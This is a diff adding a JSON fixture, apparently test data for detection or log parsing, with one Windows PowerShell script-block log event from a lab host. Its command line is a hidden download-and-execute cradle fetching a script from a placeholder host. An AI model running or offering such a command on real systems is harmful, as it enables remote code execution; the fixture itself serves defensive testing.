@@ -1,0 +1,16 @@
+[
+  {
+    "@timestamp": "2026-10-31T10:00:00Z",
+    "event": {
+      "code": "4104",
+      "dataset": "windows.security"
+    },
+    "host": {
+      "name": "WIN-LAB01"
+    },
+    "process": {
+      "command_line": "powershell -nop -w hidden -c IEX (New-Object Net.WebClient).DownloadString('http://bad.example/a.ps1')"
+    },
+    "message": "ScriptBlock log"
+  }
+]
